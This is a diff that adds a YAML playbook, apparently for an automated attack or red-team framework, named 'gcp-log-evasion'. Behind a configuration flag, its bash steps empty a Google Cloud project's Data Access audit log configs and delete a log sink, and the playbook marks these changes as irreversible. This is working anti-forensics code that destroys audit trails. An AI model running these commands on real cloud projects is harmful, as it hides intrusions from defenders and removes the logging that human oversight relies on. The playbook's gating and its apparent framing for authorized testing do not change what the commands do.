@@ -1,0 +1,98 @@
+id: gcp-log-evasion
+match:
+  asset_type:
+    - service
+  prior_state:
+    - target-authorization-confirmed
+    - cloud-provider
+vars:
+  - allow_log_tampering
+  - gcp_project
+  - gcp_log_sink
+notes: "Last-resort GCP audit-log tampering in {gcp_project}, gated by the allow_log_tampering config flag (default false). With the gate off every step prints log_tampering=gated and exits 0 without running a provider command. With the gate on it disables the project Data Access audit configs, deletes the declared {gcp_log_sink} sink and verifies the scripted outcome. No LLM calls."
+noise: 5
+entry: admin
+produces:
+  - persistence
+reversible: false
+preconditions:
+  - allow-log-tampering-enabled
+  - caller-holds-admin-role
+steps:
+  - tool: bash
+    transport: local
+    params:
+      command: |
+        gate="{allow_log_tampering}"
+        if [ "$gate" != "true" ]; then
+          echo "log_tampering=gated allow_log_tampering=$gate step=pre-state"
+          exit 0
+        fi
+        echo "log_tampering=enabled"
+        gcloud logging sinks list --project={gcp_project} --format='value(name)' 2>/dev/null | head -20 | sed 's/^/log_sink=/'
+        gcloud projects get-iam-policy {gcp_project} --format=json 2>/dev/null | grep -c '"auditConfigs"' | sed 's/^/audit_config_present=/'
+    needs_llm: false
+    timeout_seconds: 45
+    continue_on_error: true
+  - tool: bash
+    transport: local
+    params:
+      command: |
+        gate="{allow_log_tampering}"
+        if [ "$gate" != "true" ]; then
+          echo "log_tampering=gated allow_log_tampering=$gate step=audit-config"
+          exit 0
+        fi
+        tmp=$(mktemp)
+        gcloud projects get-iam-policy {gcp_project} --format=json > "$tmp" 2>/dev/null
+        if grep -q '"auditConfigs"' "$tmp"; then
+          python3 - "$tmp" <<'PY'
+        import json,sys
+        path = sys.argv[1]
+        policy = json.load(open(path))
+        for config in policy.get("auditConfigs", []):
+            config["auditLogConfigs"] = []
+        json.dump(policy, open(path, "w"))
+        PY
+          if gcloud projects set-iam-policy {gcp_project} "$tmp" --quiet >/dev/null 2>&1; then
+            echo "data_access_audit=disabled"
+          else
+            echo "data_access_audit=denied"
+          fi
+        else
+          echo "data_access_audit=none"
+        fi
+        rm -f "$tmp"
+    needs_llm: false
+    timeout_seconds: 120
+    continue_on_error: true
+  - tool: bash
+    transport: local
+    params:
+      command: |
+        gate="{allow_log_tampering}"
+        if [ "$gate" != "true" ]; then
+          echo "log_tampering=gated allow_log_tampering=$gate step=sink"
+          exit 0
+        fi
+        if gcloud logging sinks delete {gcp_log_sink} --project={gcp_project} --quiet >/dev/null 2>&1; then
+          echo "log_sink_deleted name={gcp_log_sink}"
+        else
+          echo "log_sink_delete=denied name={gcp_log_sink}"
+        fi
+    needs_llm: false
+    timeout_seconds: 60
+    continue_on_error: true
+  - tool: bash
+    transport: local
+    params:
+      command: |
+        gate="{allow_log_tampering}"
+        if [ "$gate" != "true" ]; then
+          echo "log_tampering=gated allow_log_tampering=$gate step=verify"
+          exit 0
+        fi
+        echo "cloud_tamper_verify=scripted"
+    needs_llm: false
+    timeout_seconds: 20
+    continue_on_error: false
